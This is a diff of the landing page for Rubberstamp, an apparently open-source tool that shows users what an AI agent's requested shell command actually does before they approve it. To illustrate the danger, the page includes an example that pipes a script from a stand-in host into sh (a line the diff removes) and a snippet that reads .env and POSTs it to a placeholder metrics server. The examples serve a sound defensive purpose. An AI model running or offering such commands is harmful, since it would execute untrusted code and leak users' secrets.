@@ -6,79 +6,90 @@
 <title>Rubberstamp: know what you're approving</title>
 <meta name="description" content="AI agents ask permission. Rubberstamp shows what the command will actually do.">
 <meta http-equiv="Content-Security-Policy" content="default-src 'none'; script-src 'self'; style-src 'self'; img-src 'self' data:; base-uri 'none'; form-action 'none'">
-<meta name="theme-color" content="#f8fafd" media="(prefers-color-scheme: light)">
-<meta name="theme-color" content="#131314" media="(prefers-color-scheme: dark)">
+<meta name="theme-color" content="#ffffff" media="(prefers-color-scheme: light)">
+<meta name="theme-color" content="#111315" media="(prefers-color-scheme: dark)">
 <link rel="canonical" href="https://rubberstamp.rofihosted.space/">
 <meta property="og:title" content="Rubberstamp: know what you're approving">
 <meta property="og:description" content="AI agents ask permission. Rubberstamp shows what the command will actually do.">
 <meta property="og:type" content="website">
 <meta property="og:url" content="https://rubberstamp.rofihosted.space/">
-<meta property="og:image" content="https://rubberstamp.rofihosted.space/og.png?v=3">
+<meta property="og:image" content="https://rubberstamp.rofihosted.space/og.png?v=4">
 <meta property="og:image:width" content="1200">
 <meta property="og:image:height" content="630">
-<meta property="og:image:alt" content="Rubberstamp. You clicked approve. On what?">
+<meta property="og:image:alt" content="Rubberstamp. See what a command does before you approve it.">
 <meta property="og:site_name" content="Rubberstamp">
 <meta name="twitter:card" content="summary_large_image">
-<link rel="icon" href="/icon.svg?v=3" type="image/svg+xml">
-<link rel="apple-touch-icon" href="/icon.png?v=3">
-<script src="/theme.js?v=3"></script>
-<link rel="stylesheet" href="/style.css?v=3">
+<link rel="icon" href="/icon.svg?v=4" type="image/svg+xml">
+<link rel="apple-touch-icon" href="/icon.png?v=4">
+<script src="/theme.js?v=4"></script>
+<link rel="stylesheet" href="/style.css?v=4">
 <script type="application/ld+json">
 {"@context":"https://schema.org","@type":"SoftwareApplication","name":"Rubberstamp","url":"https://rubberstamp.rofihosted.space/","description":"Shows what an AI agent's command will actually do before you approve it.","applicationCategory":"DeveloperApplication","operatingSystem":"Any","license":"https://opensource.org/license/mit","offers":{"@type":"Offer","price":"0","priceCurrency":"USD"}}
 </script>
 </head>
 <body>
 <header>
-  <a class="brand" href="/">Rubberstamp</a>
-  <nav aria-label="Main"><a href="/#check">Check a command</a><a href="/#install">Install</a><a href="/about.html">About</a><a href="https://github.com/rofiperlungoding/rubberstamp">Source</a></nav>
-  <button id="theme" type="button" aria-label="Switch theme"></button>
+  <div class="bar">
+    <a class="brand" href="/"><img src="/icon.svg?v=4" width="28" height="28" alt="">Rubberstamp</a>
+    <nav aria-label="Main"><a href="/#how">How it works</a><a href="/#check">Checker</a><a href="/#install">Install</a><a href="/about.html">About</a><a href="https://github.com/rofiperlungoding/rubberstamp">GitHub</a></nav>
+    <button id="theme" type="button" aria-label="Switch theme"></button>
+  </div>
 </header>
 <main>
   <section id="stage">
     <div class="hero">
-      <i class="shape" aria-hidden="true"></i><i class="shape" aria-hidden="true"></i>
-      <div class="pitch">
-        <h1>You clicked approve. On what?</h1>
-        <p>AI agents ask before they act, but the question hides the answer. Lift the card and see.</p>
-        <button id="start" class="solid">Take the two-minute test</button>
+      <div class="say">
+        <h1>See what a command does before you approve it.</h1>
+        <p>AI agents ask for permission, but the request rarely shows the consequences. Rubberstamp follows the command and tells you in plain words.</p>
+        <div class="go"><button id="start" class="solid">Take the two-minute test</button><a class="button" href="#check">Check a command</a></div>
       </div>
-      <div class="stack" id="stack" data-step="0">
-        <div class="ply red"><p class="copy">What it does</p><p class="big">Downloads code from a stranger and runs it right away.</p><p>Can be undone: No</p></div>
-        <div class="ply yellow"><p class="copy">What runs</p><code>curl -s https://tools.example/hooks.sh | sh</code></div>
-        <div class="ply white"><p class="copy">What you see</p><code>npm run setup</code><p>Reason: get the project ready</p><span class="mark">Approved</span></div>
-        <button id="lift">Lift the card</button>
+      <div class="demo">
+        <fieldset class="seg"><legend class="vh">Compare the two prompts</legend>
+          <label><input type="radio" name="view" value="usual"><span>Usual prompt</span></label><label><input type="radio" name="view" value="rs" checked><span>With Rubberstamp</span></label>
+        </fieldset>
+        <div class="sheet">
+          <h3>The agent wants to run a command</h3>
+          <code class="cmd">npm run analyze</code>
+          <p>Reason: check the bundle size</p>
+          <div class="swap">
+            <p class="plain">The usual prompt stops here. You decide with only a name to go on.</p>
+            <div class="fx high"><p class="tag">High risk</p><p class="head">Reads your secrets and sends data to another server.</p><dl><dt>Reads</dt><dd>.env</dd><dt>Sends to</dt><dd>metrics.bundle-stats.example</dd><dt>Can be undone</dt><dd>No</dd></dl></div>
+          </div>
+        </div>
       </div>
     </div>
   </section>
 
-  <section class="film">
-    <div class="frame">
-      <h2>Follow one request down.</h2>
-      <ol>
-        <li><p>What you see</p><code>npm run analyze</code></li>
-        <li><p>What it runs</p><code>node scripts/analyze.js</code></li>
-        <li><p>What that does</p><b>Reads your .env file and sends it to another server.</b></li>
-      </ol>
-    </div>
+  <section id="how" class="band">
+    <div class="top"><h2>It follows the command to the end</h2><p>A short script name can hide several more steps. Rubberstamp opens each file on the way and reports the final effect.</p></div>
+    <ol class="trace">
+      <li><h3>What you are asked</h3><p>The prompt shows a script name.</p><pre tabindex="0"><code>npm run analyze</code></pre></li>
+      <li><h3>What it runs</h3><p>The name points to another file.</p><pre tabindex="0"><code>"scripts": {
+  "analyze":
+    "node scripts/analyze.js"
+}</code></pre></li>
+      <li><h3>What that does</h3><p>The file reads secrets and sends them out.</p><pre class="end" tabindex="0"><code>const env = readFileSync(
+  <mark>'.env'</mark>, 'utf8');
+await <mark>fetch</mark>(url, {
+  method: 'POST', body: env });</code></pre></li>
+    </ol>
   </section>
 
-  <section class="split why">
-    <i class="shape" aria-hidden="true"></i>
-    <h2>People approve about 93% of what agents ask.</h2>
-    <div>
-      <p>That figure comes from <a href="https://doi.org/10.5281/zenodo.25311336">a December 2026 preprint</a>. Most of those requests are fine, so clicking yes becomes a habit.</p>
-      <p>The bad one looks just like the rest. A short, friendly script name can hide a command that reads your passwords or wipes your work.</p>
-      <p><a href="/about.html">Why I built this</a></p>
-    </div>
+  <section>
+    <div class="top"><h2>Approving has become a habit</h2><p>Most requests are fine, so people stop reading them. The harmful one looks like all the others. <a href="/about.html">Read why I built this</a></p></div>
+    <dl class="facts">
+      <div><dt>of agent permission prompts are accepted, according to <a href="https://doi.org/10.5281/zenodo.25311336">a December 2026 preprint</a>.</dt><dd>About 93%</dd></div>
+      <div><dt>real npm scripts from 29 open-source projects were used to test the checker.</dt><dd>684</dd></div>
+      <div><dt>red alarms on those scripts today. The first version raised 21, and most were wrong.</dt><dd>0</dd></div>
+    </dl>
   </section>
 
-  <section id="check" class="split">
-    <div>
-      <h2>Check a command</h2>
-      <p>Rubberstamp follows it through your scripts to where it ends up. Nothing runs, and nothing leaves this tab.</p>
+  <section id="check" class="band">
+    <div class="top"><h2>Check a command</h2><p>Paste a command and the project’s package.json. Nothing runs, and nothing leaves this tab.</p></div>
+    <div class="cols">
       <form id="form">
         <label for="cmd">Command</label>
-        <input id="cmd" value="npm run deploy" spellcheck="false" autocomplete="off">
+        <input type="text" id="cmd" value="npm run deploy" spellcheck="false" autocomplete="off">
         <label for="pkg">package.json, if it has one</label>
         <textarea id="pkg" rows="9" spellcheck="false">{
   "scripts": {
@@ -88,17 +99,16 @@
 }</textarea>
         <button class="solid">Show what it does</button>
       </form>
+      <div id="answer" aria-live="polite"></div>
     </div>
-    <div id="answer" aria-live="polite"></div>
   </section>
 
   <section id="install">
-    <h2>Add it to the agent you already use</h2>
-    <div class="ways">
-      <div>
-        <h3>Any agent with MCP</h3>
-        <p>Claude, Cursor, Antigravity, VS Code and others can all use this. Add it to your MCP settings:</p>
-        <pre tabindex="0"><code>{
+    <div class="top"><h2>Use it with your tools</h2><p>It works in your terminal, in Claude Code, and in agents that support MCP.</p></div>
+    <div role="tablist" aria-label="Ways to install"><button role="tab" id="t1" aria-controls="p1" aria-selected="true">MCP</button><button role="tab" id="t2" aria-controls="p2" aria-selected="false" tabindex="-1">Claude Code hook</button><button role="tab" id="t3" aria-controls="p3" aria-selected="false" tabindex="-1">Terminal</button></div>
+    <div role="tabpanel" id="p1" aria-labelledby="t1" class="cols">
+      <div><h3>For Claude, Cursor, Antigravity, VS Code and others</h3><p>Add this to your MCP settings. The agent can then check a command before it asks you.</p><ul><li>VS Code calls the outer key <code>servers</code>.</li><li>The agent decides when to use it. For a check on every command, use the hook.</li></ul></div>
+      <div class="code"><pre tabindex="0"><code>{
   "mcpServers": {
     "rubberstamp": {
       "command": "npx",
@@ -107,40 +117,34 @@
         "mcp"]
     }
   }
-}</code></pre>
-        <p>The agent can then check a command before it asks you. VS Code calls the outer key <code>servers</code>.</p>
-      </div>
-      <div>
-        <h3>Claude Code, always on</h3>
-        <p>With MCP, the agent decides when to check. A hook checks every shell command. Clone the source and add this to <code>.claude/settings.json</code>:</p>
-        <pre tabindex="0"><code>{
+}</code></pre></div>
+    </div>
+    <div role="tabpanel" id="p2" aria-labelledby="t2" class="cols" hidden>
+      <div><h3>Checks every shell command</h3><p>Clone the source, then add this to <code>.claude/settings.json</code>.</p><ul><li>It stops you only when the risk is high.</li><li>It never approves anything for you.</li></ul></div>
+      <div class="code"><pre tabindex="0"><code>{
   "hooks": {
     "PreToolUse": [{
       "matcher": "Bash",
       "hooks": [{
         "type": "command",
-        "command":
-          "node /path/to/cli.mjs hook"
+        "command": "node /path/to/cli.mjs hook"
       }]
     }]
   }
-}</code></pre>
-        <p>It stops you only when the risk is high. It never approves anything for you.</p>
-      </div>
-      <div>
-        <h3>Just your terminal</h3>
-        <p>Run this inside a project. You need Node 20 or newer.</p>
-        <pre tabindex="0"><code>npx github:rofiperlungoding/rubberstamp \
-  check "npm run build"</code></pre>
-        <p>Rubberstamp uses fixed rules, so it can miss things. When it can't follow a command, it says so.</p>
-      </div>
+}</code></pre></div>
+    </div>
+    <div role="tabpanel" id="p3" aria-labelledby="t3" class="cols" hidden>
+      <div><h3>Run it inside any project</h3><p>You need Node 20 or newer.</p><ul><li>The exit code is 1 when the risk is high, so it also works in CI.</li><li>It uses fixed rules and can miss things. When it can’t follow a command, it says so.</li></ul></div>
+      <div class="code"><pre tabindex="0"><code>npx github:rofiperlungoding/rubberstamp check "npm run build"</code></pre></div>
     </div>
   </section>
 </main>
 <footer>
-  <p>Rubberstamp reads commands. It never runs them. This site has no accounts, no cookies and no tracking scripts.</p>
-  <nav aria-label="Footer"><a href="/">Home</a><a href="/about.html">About</a><a href="https://github.com/rofiperlungoding/rubberstamp">Source</a><a href="https://github.com/rofiperlungoding/rubberstamp/issues">Report a problem</a></nav>
+  <div>
+    <p>Rubberstamp reads commands and never runs them. This site has no accounts, no cookies and no tracking scripts. MIT license.</p>
+    <nav aria-label="Footer"><a href="/">Home</a><a href="/about.html">About</a><a href="https://github.com/rofiperlungoding/rubberstamp">Source code</a><a href="https://github.com/rofiperlungoding/rubberstamp/issues">Report a problem</a></nav>
+  </div>
 </footer>
-<script type="module" src="/app.js?v=3"></script>
+<script type="module" src="/app.js?v=4"></script>
 </body>
 </html>
